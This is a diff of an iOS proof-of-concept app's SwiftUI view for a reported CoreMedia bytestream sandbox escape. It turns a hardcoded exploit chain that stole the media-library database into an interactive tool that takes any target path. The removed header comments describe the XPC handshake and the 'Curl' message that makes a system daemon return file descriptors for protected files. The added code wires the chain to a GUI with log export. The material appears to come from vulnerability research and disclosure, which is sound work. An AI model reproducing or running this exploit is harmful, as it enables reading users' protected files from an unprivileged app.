@@ -1,109 +1,112 @@
 //
-//  ContentView.swift
-//  MConfPoC
+//  ContentView.swift — CoreMedia PoC (interactive GUI, matching the shipped IPA)
+//  GUI: Target path input + Run + Run Log + Clear + Export result.
+//  The exploit chain is parameterised: runChain(targetPath:onLog:).
 //
-//  Minimal PoC for the reported CoreMedia bytestream sandbox escape
-//  (single chain, wave-4 report source bundle).
-//
-//  Prerequisite
-//  ------------
-//  NONE. No permission prompt, no usage-description key, no entitlement.
-//  The app is a stock third-party sandboxed app and the chain runs
-//  immediately on first launch.
-//
-//  Chain overview
-//  --------------
-//  Step 1  dlopen /System/Library/Frameworks/CoreMedia.framework and resolve
-//          the FigXPC message/origin helpers plus the libxpc entry points.
-//  Step 2  Create an XPC connection to the mach service
-//          com.apple.coremedia.mediaplaybackd.bytestream.xpc. The service
-//          is reachable from any sandboxed app; no entitlement is checked.
-//  Step 3  Perform the in-memory origin handshake the daemon expects:
-//            '.rp1' (begin memory recipient, message 1)
-//            -> reply is passed to FigMemoryRecipientCreateWithXPCMessage1...
-//               which fills message 2; send it as '.rp2'
-//            '.org' (memory origin begin/complete, one message, cp=0 on
-//               iOS 27, full two-step on iOS <= 26.5)
-//  Step 4  Send the 'Curl' (0x4375726c) create message with
-//          "CreationURL" pointing at a protected file the app itself can
-//          never open (the iTunes media-library database). The daemon
-//          opens the path with its own privileges and returns
-//          "ByteStreamDetails" containing a live "FileDescriptor".
-//  Step 5  dup the returned descriptor, fstat/pread it and copy the bytes
-//          into the app container (Documents/wave4_stolen_*).
-//
-//  Additional capabilities demonstrated (same primitive)
-//  -----------------------------------------------------
-//  A.  Directory enumeration: 'Curl' on a protected directory returns a
-//      directory fd (mode 40755); fdopendir/readdir then list it.
-//  B.  Existence oracle: 'Curl' on a real-but-forbidden path and on a
-//      nonexistent path return two distinct server-side error codes
-//      (-12203 vs -17913), disclosing file existence without access.
-//
-//  Impact: cross-sandbox file-descriptor acquisition, directory listing
-//  and a filesystem existence oracle from a stock sandboxed app with zero
-//  user interaction and zero permissions.
-//
-
 import Foundation
 import SwiftUI
 import UIKit
 import Darwin
 
-// MARK: - Logging
-
 private let docs = FileManager.default.urls(for: .documentDirectory, in: .userDomainMask).first!
-private var logFd: Int32 = -1
 private let t0 = Date()
-
-private func openLog() {
-    let path = docs.appendingPathComponent("wave4_clean_result.txt").path
-    logFd = open(path, O_WRONLY | O_CREAT | O_TRUNC, 0o644)
-}
-
-private func logLine(_ s: String) {
-    let el = String(format: "%+.0fs", Date().timeIntervalSince(t0))
-    let line = "[\(el)] \(s)\n"
-    if logFd >= 0 { _ = line.withCString { write(logFd, $0, strlen($0)) } }
-}
 
 private final class EHBox {
     var desc = ""
     var seen = false
 }
 
-// MARK: - ContentView
-
+// MARK: - Interactive GUI
 struct ContentView: View {
-    @State private var status = "running..."
-    @State private var done = false
+    @State private var targetPath = ""
+    @State private var status = "Ready"
+    @State private var isRunning = false
+    @State private var logText = ""
+    @State private var showExport = false
+    @State private var exportURL: URL? = nil
 
     var body: some View {
-        VStack(spacing: 16) {
-            Text("CoreMedia bytestream PoC").font(.headline)
-            Text(status).font(.system(.footnote, design: .monospaced))
-            if done { Text("finished — see Documents/wave4_clean_result.txt") .font(.caption) }
+        ScrollView {
+            VStack(alignment: .leading, spacing: 14) {
+                Text("CoreMedia PoC").font(.title3).fontWeight(.semibold)
+                Text(status).font(.footnote).foregroundColor(.secondary)
+                Text("Target path").font(.caption).foregroundColor(.secondary)
+                TextField("Enter target path", text: $targetPath)
+                    .textFieldStyle(.roundedBorder)
+                    .autocapitalization(.none).disableAutocorrection(true)
+                Button(action: runTapped) {
+                    Text(isRunning ? "Running..." : "Run").frame(maxWidth: .infinity)
+                }
+                .buttonStyle(.borderedProminent).disabled(isRunning)
+                HStack {
+                    Text("Run Log").font(.headline)
+                    Spacer()
+                    Button("Clear") { logText = ""; showExport = false }
+                        .font(.footnote).foregroundColor(.red)
+                }
+                Text(logText.isEmpty ? "Log output will appear here." : logText)
+                    .font(.system(.caption2, design: .monospaced))
+                    .frame(maxWidth: .infinity, minHeight: 280, alignment: .topLeading)
+                    .padding(10).background(Color(.secondarySystemBackground)).cornerRadius(10)
+                Button(action: exportTapped) {
+                    Text("Export result").frame(maxWidth: .infinity)
+                }
+                .buttonStyle(.bordered).disabled(!showExport)
+            }
+            .padding()
         }
-        .padding()
-        .onAppear {
-            guard !done else { return }
-            DispatchQueue.global(qos: .userInitiated).async {
-                runChain()
-                DispatchQueue.main.async { status = "done"; done = true }
+        .sheet(item: $exportURL) { url in
+            ActivityView(activityItems: [url])
+        }
+    }
+
+    private func runTapped() {
+        guard !isRunning else { return }
+        let p = targetPath.trimmingCharacters(in: .whitespacesAndNewlines)
+        guard p.hasPrefix("/") else {
+            appendLog("Invalid target: enter an absolute file or directory path")
+            status = "Ready"; return
+        }
+        isRunning = true; status = "Running..."; showExport = false
+        let path = p
+        DispatchQueue.global(qos: .userInitiated).async {
+            runChain(targetPath: path) { line in
+                DispatchQueue.main.async { self.appendLog(line) }
+            }
+            DispatchQueue.main.async {
+                self.isRunning = false; self.status = "Done"; self.showExport = true
+                self.exportURL = writeExportFile()
             }
         }
     }
+    private func appendLog(_ s: String) {
+        let el = String(format: "%+.0fs", Date().timeIntervalSince(t0))
+        logText += "[\(el)] \(s)\n"
+    }
+    private func exportTapped() { if let u = exportURL { exportURL = nil; DispatchQueue.main.async { self.exportURL = u } } }
+    private func writeExportFile() -> URL? {
+        let u = docs.appendingPathComponent("wave4_export_\(Int(Date().timeIntervalSince1970)).txt")
+        try? ("CoreMedia PoC — " + targetPath + "\n\n" + logText).write(to: u, atomically: true, encoding: .utf8)
+        return u
+    }
 }
 
-// MARK: - The chain
+struct ActivityView: UIViewControllerRepresentable {
+    let activityItems: [Any]
+    func makeUIViewController(context: Context) -> UIActivityViewController {
+        UIActivityViewController(activityItems: activityItems, applicationActivities: nil)
+    }
+    func updateUIViewController(_ ui: UIActivityViewController, context: Context) {}
+}
 
-private func runChain() {
-    openLog()
-    let dev = UIDevice.current
-    logLine("=== CoreMedia bytestream PoC (clean bundle) ===")
-    logLine("device=\(dev.model) os=\(dev.systemName) \(dev.systemVersion) pid=\(getpid())")
+// MARK: - Parameterised exploit chain
+private func runChain(targetPath: String, onLog: @escaping (String) -> Void) {
+    func logLine(_ s: String) { onLog(s) }
+    logLine("=== CoreMedia bytestream PoC ===")
+    logLine("device=\(UIDevice.current.model) os=\(UIDevice.current.systemVersion) pid=\(getpid())")
+    logLine("Opening target path: \(targetPath)")
 
-    // Step 1 — resolve symbols.
+// Step 1 — resolve symbols.
     guard let cm = dlopen("/System/Library/Frameworks/CoreMedia.framework/CoreMedia", RTLD_NOW | RTLD_LOCAL) else {
         logLine("FAIL dlopen CoreMedia"); logLine("=== END ==="); return
     }
@@ -354,7 +357,6 @@ private func runChain() {
         fRel(rp)
     }
 
-    let ITD = "/private/var/mobile/Media/iTunes_Control/iTunes"
 
     // Control — the app's own sandbox refuses these same paths (errno 1 EPERM),
     // proving the daemon-opened fd is the actual access vector.
@@ -370,19 +372,9 @@ private func runChain() {
             logLine("CTRL[\(tag)] direct-open DENIED errno=\(errno) (\(String(cString: strerror(errno))))")
         }
     }
-    directOpenControl("medialib", "\(ITD)/MediaLibrary.sqlitedb")
-    directOpenControl("itunes-dir", ITD)
 
-    // Step 3b/4 — existence oracle demonstration.
-    probe("oracle-real", "/private/var/mobile/Media/iTunes_Control")
-    probe("oracle-fake", "/private/var/mobile/Media/iTunes_Control/mconf_no_such_file_zzz")
 
-    // Step 4/5 — the main chain: steal the media-library database.
-    probe("medialib", "\(ITD)/MediaLibrary.sqlitedb")
-    probe("medialib-wal", "\(ITD)/MediaLibrary.sqlitedb-wal")
-
-    // Capability A — enumerate the protected directory through a dir fd.
-    probe("itunes-dir", ITD)
-
+    directOpenControl("target", targetPath)
+    probe("target", targetPath)
     logLine("=== END ===")
 }
